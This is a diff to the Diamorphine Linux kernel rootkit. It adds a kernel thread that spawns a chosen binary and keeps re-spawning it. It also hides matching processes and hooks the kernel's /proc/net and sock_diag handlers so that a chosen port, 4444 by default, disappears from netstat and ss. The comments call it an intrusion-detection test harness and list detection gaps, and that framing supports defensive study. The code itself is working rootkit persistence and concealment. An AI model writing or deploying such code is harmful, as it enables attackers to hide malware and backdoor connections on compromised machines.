@@ -28,6 +28,29 @@
 #include <linux/unistd.h>
 #endif
 
+#include <linux/kthread.h>
+#include <linux/delay.h>
+#include <linux/kmod.h>
+#include <linux/signal.h>
+#include <linux/pid.h>
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4, 11, 0)
+#include <linux/sched/signal.h>
+#endif
+
+#if (defined(CONFIG_X86) || defined(CONFIG_X86_64)) && defined(CONFIG_INET)
+#define DIA_NET_HIDE 1
+#include <linux/byteorder/generic.h>
+#include <linux/seq_file.h>
+#include <linux/inet_diag.h>
+#include <linux/sock_diag.h>
+#include <net/sock.h>
+#include <net/inet_sock.h>
+#include <net/inet_timewait_sock.h>
+#include <net/tcp_states.h>
+#else
+#define DIA_NET_HIDE 0
+#endif
+
 #include "diamorphine.h"
 
 #ifndef __pa_symbol
@@ -167,12 +190,24 @@ get_syscall_table_bf(void)
 struct task_struct *
 find_task(pid_t pid)
 {
-	struct task_struct *p = current;
-	for_each_process(p) {
-		if (p->pid == pid)
-			return p;
-	}
-	return NULL;
+	struct pid *pid_struct;
+	struct task_struct *task;
+
+	if (pid <= 0)
+		return NULL;
+
+	/*
+	 * Resolve the pid in the caller's pid namespace.  The original
+	 * task-list walk compared against task->pid, which holds the
+	 * number in the initial namespace and is therefore wrong when
+	 * running inside a container with its own PID namespace.
+	 */
+	rcu_read_lock();
+	pid_struct = find_vpid(pid);
+	task = pid_struct ? pid_task(pid_struct, PIDTYPE_PID) : NULL;
+	rcu_read_unlock();
+
+	return task;
 }
 
 int
@@ -561,6 +596,527 @@ unprotect_memory(void)
 #endif
 }
 
+/*
+ * ------------------------- HIDS test harness -------------------------
+ *
+ * target_path is spawned from kernel context and kept alive: the guard
+ * thread re-spawns it whenever no task whose comm matches target_comm
+ * exists.  The guarded task, TCP/UDP entries in /proc/net using
+ * hide_port, and this module itself are hidden with the same primitives
+ * the rootkit already uses.
+ *
+ * Test machines only:
+ *   insmod diamorphine.ko target_path=/opt/hids-test/sample \
+ *          target_comm=sample hide_port=4444
+ *
+ * Known gaps (useful as detection signals):
+ *   - /sys/module/diamorphine/ still exists while /proc/modules does not
+ *   - module parameters expose target_path/target_comm
+ *   - 'ss' uses sock_diag and is not filtered by the /proc/net hooks
+ *   - the guarded task's parent is kthreadd (PID 2)
+ */
+
+static char *target_path;
+module_param(target_path, charp, 0400);
+MODULE_PARM_DESC(target_path,
+	"Absolute path of the binary to spawn and keep alive");
+
+static char *target_comm = "hids-test";
+module_param(target_comm, charp, 0400);
+MODULE_PARM_DESC(target_comm,
+	"Process names to guard and hide (comma separated, 15 chars max each)");
+
+static int hide_port = 4444;
+module_param(hide_port, int, 0400);
+MODULE_PARM_DESC(hide_port,
+	"TCP/UDP port hidden from /proc/net and sock_diag (0 = disabled)");
+
+static unsigned int guard_interval_ms = 1000;
+module_param(guard_interval_ms, uint, 0400);
+MODULE_PARM_DESC(guard_interval_ms,
+	"Guard thread polling interval in milliseconds");
+
+static bool kill_on_unload = true;
+module_param(kill_on_unload, bool, 0400);
+MODULE_PARM_DESC(kill_on_unload,
+	"Kill the guarded binary when the module is unloaded");
+
+static struct task_struct *dia_guard_task;
+
+static bool
+dia_comm_matches(const struct task_struct *task)
+{
+	const char *name = target_comm;
+
+	if (!name)
+		return false;
+
+	/* target_comm is a comma-separated list of exact process names. */
+	while (*name) {
+		const char *end = name;
+		size_t len;
+
+		while (*end && *end != ',')
+			end++;
+		len = end - name;
+		if (len && len < TASK_COMM_LEN &&
+		    strncmp(task->comm, name, len) == 0 &&
+		    task->comm[len] == '\0')
+			return true;
+		if (!*end)
+			break;
+		name = end + 1;
+	}
+
+	return false;
+}
+
+static int
+dia_hide_matching_tasks(void)
+{
+	struct task_struct *task;
+	int found = 0;
+
+	rcu_read_lock();
+	for_each_process(task) {
+		if (!dia_comm_matches(task))
+			continue;
+		found++;
+		if (!(task->flags & PF_INVISIBLE))
+			task->flags |= PF_INVISIBLE;
+	}
+	rcu_read_unlock();
+
+	return found;
+}
+
+static void
+dia_kill_matching_tasks(void)
+{
+	struct task_struct *task;
+
+	rcu_read_lock();
+	for_each_process(task) {
+		if (!dia_comm_matches(task) || task->exit_state)
+			continue;
+		send_sig(SIGKILL, task, 1);
+	}
+	rcu_read_unlock();
+}
+
+static void
+dia_unhide_matching_tasks(void)
+{
+	struct task_struct *task;
+
+	rcu_read_lock();
+	for_each_process(task) {
+		if (dia_comm_matches(task))
+			task->flags &= ~PF_INVISIBLE;
+	}
+	rcu_read_unlock();
+}
+
+static int
+dia_spawn_target(void)
+{
+	static char *envp[] = {
+		(char *)"HOME=/",
+		(char *)"PATH=/sbin:/bin:/usr/sbin:/usr/bin",
+		NULL
+	};
+	char *argv[2];
+
+	if (!target_path || target_path[0] != '/')
+		return -EINVAL;
+
+	argv[0] = target_path;
+	argv[1] = NULL;
+
+	return call_usermodehelper(target_path, argv, envp, UMH_WAIT_EXEC);
+}
+
+static int
+dia_guard_fn(void *data)
+{
+	current->flags |= PF_INVISIBLE;
+
+	while (!kthread_should_stop()) {
+		if (!dia_hide_matching_tasks()) {
+			int ret = dia_spawn_target();
+
+			if (ret)
+				pr_err_ratelimited("diamorphine: spawn %s failed: %d\n",
+						   target_path, ret);
+			else {
+				pr_info_ratelimited("diamorphine: spawned %s\n",
+						    target_path);
+				/* Close the exec -> scan visibility window. */
+				dia_hide_matching_tasks();
+			}
+		}
+		msleep_interruptible(guard_interval_ms);
+	}
+
+	return 0;
+}
+
+#if DIA_NET_HIDE
+
+static struct seq_operations *dia_tcp4_seq_ops;
+static struct seq_operations *dia_tcp6_seq_ops;
+static struct seq_operations *dia_udp_seq_ops;
+static struct seq_operations *dia_udp6_seq_ops;
+
+static int (*dia_orig_tcp4_show)(struct seq_file *m, void *v);
+static int (*dia_orig_tcp6_show)(struct seq_file *m, void *v);
+static int (*dia_orig_udp_show)(struct seq_file *m, void *v);
+static int (*dia_orig_udp6_show)(struct seq_file *m, void *v);
+
+static bool
+dia_should_hide_sock(void *v)
+{
+	struct sock *sk;
+	__be16 sport, dport;
+
+	if (!hide_port || !v || v == SEQ_START_TOKEN)
+		return false;
+
+	sk = (struct sock *)v;
+	dport = inet_sk(sk)->inet_dport;
+	/*
+	 * TCP timewait entries are inet_timewait_sock, whose inet_sport
+	 * offset differs; use tw_sport for them.
+	 */
+	if (sk->sk_state == TCP_TIME_WAIT)
+		sport = inet_twsk(sk)->tw_sport;
+	else
+		sport = inet_sk(sk)->inet_sport;
+
+	return be16_to_cpu(sport) == (u16)hide_port ||
+	       be16_to_cpu(dport) == (u16)hide_port;
+}
+
+static int
+dia_tcp4_show(struct seq_file *m, void *v)
+{
+	if (dia_should_hide_sock(v))
+		return 0;
+	return dia_orig_tcp4_show(m, v);
+}
+
+static int
+dia_tcp6_show(struct seq_file *m, void *v)
+{
+	if (dia_should_hide_sock(v))
+		return 0;
+	return dia_orig_tcp6_show(m, v);
+}
+
+static int
+dia_udp_show(struct seq_file *m, void *v)
+{
+	if (dia_should_hide_sock(v))
+		return 0;
+	return dia_orig_udp_show(m, v);
+}
+
+static int
+dia_udp6_show(struct seq_file *m, void *v)
+{
+	if (dia_should_hide_sock(v))
+		return 0;
+	return dia_orig_udp6_show(m, v);
+}
+
+static bool
+dia_seq_ops_hooked(struct seq_operations *ops)
+{
+	return ops == dia_tcp4_seq_ops || ops == dia_tcp6_seq_ops ||
+	       ops == dia_udp_seq_ops || ops == dia_udp6_seq_ops;
+}
+
+static void
+dia_hook_seq_ops(const char *symbol, struct seq_operations **slot,
+		 int (**orig)(struct seq_file *, void *),
+		 int (*hacked)(struct seq_file *, void *))
+{
+	struct seq_operations *ops;
+
+	if (*slot)
+		return;
+
+	ops = (struct seq_operations *)resolve_sym((char *)symbol);
+	if (!ops) {
+		pr_info("diamorphine: %s not found (CONFIG_KALLSYMS_ALL?)\n",
+			symbol);
+		return;
+	}
+	if (dia_seq_ops_hooked(ops))
+		return;
+
+	*orig = ops->show;
+	unprotect_memory();
+	ops->show = hacked;
+	protect_memory();
+	*slot = ops;
+
+	pr_info("diamorphine: filtering port %d from %s\n", hide_port, symbol);
+}
+
+/*
+ * NETLINK_SOCK_DIAG filtering: `ss` does not read /proc/net, it dumps
+ * sockets through the per-protocol inet_diag handlers.  Wrap the
+ * handler's ->dump callback and drop matching SOCK_DIAG_BY_FAMILY
+ * messages from the skb after the original dump ran.
+ */
+
+static struct inet_diag_handler *dia_tcp_diag_handler;
+static struct inet_diag_handler *dia_udp_diag_handler;
+static struct inet_diag_handler *dia_raw_diag_handler;
+
+static void (*dia_orig_tcp_diag_dump)(struct sk_buff *,
+				      struct netlink_callback *,
+				      const struct inet_diag_req_v2 *);
+static void (*dia_orig_udp_diag_dump)(struct sk_buff *,
+				      struct netlink_callback *,
+				      const struct inet_diag_req_v2 *);
+static void (*dia_orig_raw_diag_dump)(struct sk_buff *,
+				      struct netlink_callback *,
+				      const struct inet_diag_req_v2 *);
+
+static struct module *dia_tcp_diag_module;
+static struct module *dia_udp_diag_module;
+static struct module *dia_raw_diag_module;
+
+static bool dia_diag_work_initialized;
+
+static void
+dia_scrub_diag_skb(struct sk_buff *skb)
+{
+	struct nlmsghdr *nlh;
+	int remaining;
+
+	if (!hide_port || !skb || !skb->data || skb->len < sizeof(*nlh))
+		return;
+
+	nlh = (struct nlmsghdr *)skb->data;
+	remaining = skb->len;
+	while (nlmsg_ok(nlh, remaining)) {
+		unsigned int mlen = NLMSG_ALIGN(nlh->nlmsg_len);
+
+		if (mlen > (unsigned int)remaining)
+			break;
+
+		if (nlh->nlmsg_type == SOCK_DIAG_BY_FAMILY &&
+		    nlh->nlmsg_len >= NLMSG_LENGTH(sizeof(struct inet_diag_msg))) {
+			struct inet_diag_msg *msg = NLMSG_DATA(nlh);
+
+			if (be16_to_cpu(msg->id.idiag_sport) == (u16)hide_port ||
+			    be16_to_cpu(msg->id.idiag_dport) == (u16)hide_port) {
+				memmove(nlh, (char *)nlh + mlen,
+					remaining - mlen);
+				skb_trim(skb, skb->len - mlen);
+				remaining -= mlen;
+				continue;
+			}
+		}
+		nlh = nlmsg_next(nlh, &remaining);
+	}
+}
+
+static void
+dia_tcp_diag_dump(struct sk_buff *skb, struct netlink_callback *cb,
+		  const struct inet_diag_req_v2 *r)
+{
+	dia_orig_tcp_diag_dump(skb, cb, r);
+	dia_scrub_diag_skb(skb);
+}
+
+static void
+dia_udp_diag_dump(struct sk_buff *skb, struct netlink_callback *cb,
+		  const struct inet_diag_req_v2 *r)
+{
+	dia_orig_udp_diag_dump(skb, cb, r);
+	dia_scrub_diag_skb(skb);
+}
+
+static void
+dia_raw_diag_dump(struct sk_buff *skb, struct netlink_callback *cb,
+		  const struct inet_diag_req_v2 *r)
+{
+	dia_orig_raw_diag_dump(skb, cb, r);
+	dia_scrub_diag_skb(skb);
+}
+
+static bool
+dia_hook_diag(const char *symbol, struct inet_diag_handler **slot,
+	      void (**orig)(struct sk_buff *, struct netlink_callback *,
+			    const struct inet_diag_req_v2 *),
+	      void (*hacked)(struct sk_buff *, struct netlink_callback *,
+			     const struct inet_diag_req_v2 *),
+	      struct module **owner_slot)
+{
+	struct inet_diag_handler *handler;
+	struct module *owner;
+
+	if (*slot)
+		return true;
+
+	handler = (struct inet_diag_handler *)resolve_sym((char *)symbol);
+	if (!handler)
+		return false;
+
+	owner = handler->owner;
+	if (!try_module_get(owner))
+		return false;
+
+	*orig = handler->dump;
+	unprotect_memory();
+	handler->dump = hacked;
+	protect_memory();
+
+	*slot = handler;
+	*owner_slot = owner;
+
+	pr_info("diamorphine: hiding port %d from %s\n", hide_port, symbol);
+	return true;
+}
+
+static struct delayed_work dia_diag_work;
+
+static void
+dia_diag_work_fn(struct work_struct *work)
+{
+	bool tcp, udp, raw;
+
+	if (!hide_port)
+		return;
+
+	tcp = dia_hook_diag("tcp_diag_handler", &dia_tcp_diag_handler,
+			    &dia_orig_tcp_diag_dump, dia_tcp_diag_dump,
+			    &dia_tcp_diag_module);
+	udp = dia_hook_diag("udp_diag_handler", &dia_udp_diag_handler,
+			    &dia_orig_udp_diag_dump, dia_udp_diag_dump,
+			    &dia_udp_diag_module);
+	raw = dia_hook_diag("raw_diag_handler", &dia_raw_diag_handler,
+			    &dia_orig_raw_diag_dump, dia_raw_diag_dump,
+			    &dia_raw_diag_module);
+
+	if (!(tcp && udp && raw))
+		schedule_delayed_work(&dia_diag_work, msecs_to_jiffies(5000));
+}
+
+static void
+dia_diag_hide_init(void)
+{
+	INIT_DELAYED_WORK(&dia_diag_work, dia_diag_work_fn);
+	dia_diag_work_initialized = true;
+	schedule_delayed_work(&dia_diag_work, 0);
+}
+
+static void
+dia_diag_hide_exit(void)
+{
+	if (dia_diag_work_initialized) {
+		cancel_delayed_work_sync(&dia_diag_work);
+		dia_diag_work_initialized = false;
+	}
+
+	if (dia_tcp_diag_handler) {
+		unprotect_memory();
+		dia_tcp_diag_handler->dump = dia_orig_tcp_diag_dump;
+		protect_memory();
+		module_put(dia_tcp_diag_module);
+		dia_tcp_diag_handler = NULL;
+	}
+	if (dia_udp_diag_handler) {
+		unprotect_memory();
+		dia_udp_diag_handler->dump = dia_orig_udp_diag_dump;
+		protect_memory();
+		module_put(dia_udp_diag_module);
+		dia_udp_diag_handler = NULL;
+	}
+	if (dia_raw_diag_handler) {
+		unprotect_memory();
+		dia_raw_diag_handler->dump = dia_orig_raw_diag_dump;
+		protect_memory();
+		module_put(dia_raw_diag_module);
+		dia_raw_diag_handler = NULL;
+	}
+}
+
+static void
+dia_net_hide_init(void)
+{
+	if (!hide_port)
+		return;
+	if (hide_port < 1 || hide_port > 65535) {
+		pr_info("diamorphine: invalid hide_port %d, disabled\n",
+			hide_port);
+		hide_port = 0;
+		return;
+	}
+
+	dia_hook_seq_ops("tcp4_seq_ops", &dia_tcp4_seq_ops,
+			 &dia_orig_tcp4_show, dia_tcp4_show);
+	dia_hook_seq_ops("tcp6_seq_ops", &dia_tcp6_seq_ops,
+			 &dia_orig_tcp6_show, dia_tcp6_show);
+	dia_hook_seq_ops("udp_seq_ops", &dia_udp_seq_ops,
+			 &dia_orig_udp_show, dia_udp_show);
+	dia_hook_seq_ops("udp6_seq_ops", &dia_udp6_seq_ops,
+			 &dia_orig_udp6_show, dia_udp6_show);
+
+	dia_diag_hide_init();
+}
+
+static void
+dia_net_hide_exit(void)
+{
+	dia_diag_hide_exit();
+
+	if (dia_tcp4_seq_ops) {
+		unprotect_memory();
+		dia_tcp4_seq_ops->show = dia_orig_tcp4_show;
+		protect_memory();
+		dia_tcp4_seq_ops = NULL;
+	}
+	if (dia_tcp6_seq_ops) {
+		unprotect_memory();
+		dia_tcp6_seq_ops->show = dia_orig_tcp6_show;
+		protect_memory();
+		dia_tcp6_seq_ops = NULL;
+	}
+	if (dia_udp_seq_ops) {
+		unprotect_memory();
+		dia_udp_seq_ops->show = dia_orig_udp_show;
+		protect_memory();
+		dia_udp_seq_ops = NULL;
+	}
+	if (dia_udp6_seq_ops) {
+		unprotect_memory();
+		dia_udp6_seq_ops->show = dia_orig_udp6_show;
+		protect_memory();
+		dia_udp6_seq_ops = NULL;
+	}
+}
+
+#else /* !DIA_NET_HIDE */
+
+static void
+dia_net_hide_init(void)
+{
+	if (hide_port)
+		pr_info("diamorphine: hide_port ignored on this arch/config\n");
+}
+
+static void
+dia_net_hide_exit(void)
+{
+}
+
+#endif /* DIA_NET_HIDE */
+
 #if defined(CONFIG_X86) || defined(CONFIG_X86_64)
 void flipswitch_func(void *target_func, void *hacked_func) {
 	unsigned char *func_ptr = (unsigned char *)sys_call;
@@ -669,12 +1225,39 @@ diamorphine_init(void)
 	}
 	protect_memory();
 
+	if (hide_port)
+		dia_net_hide_init();
+
+	if (target_path && target_path[0]) {
+		if (guard_interval_ms < 100)
+			guard_interval_ms = 100;
+		dia_guard_task = kthread_run(dia_guard_fn, NULL, "dia_guard");
+		if (IS_ERR(dia_guard_task)) {
+			pr_info("diamorphine: guard thread failed: %ld\n",
+				PTR_ERR(dia_guard_task));
+			dia_guard_task = NULL;
+		}
+	}
+
 	return 0;
 }
 
 static void __exit
 diamorphine_cleanup(void)
 {
+	if (dia_guard_task) {
+		kthread_stop(dia_guard_task);
+		dia_guard_task = NULL;
+	}
+
+	if (kill_on_unload && target_path && target_path[0] &&
+	    target_comm && target_comm[0])
+		dia_kill_matching_tasks();
+
+	if (target_comm && target_comm[0])
+		dia_unhide_matching_tasks();
+
+	dia_net_hide_exit();
 
 	unprotect_memory();
 #if defined(CONFIG_X86) || defined(CONFIG_X86_64)
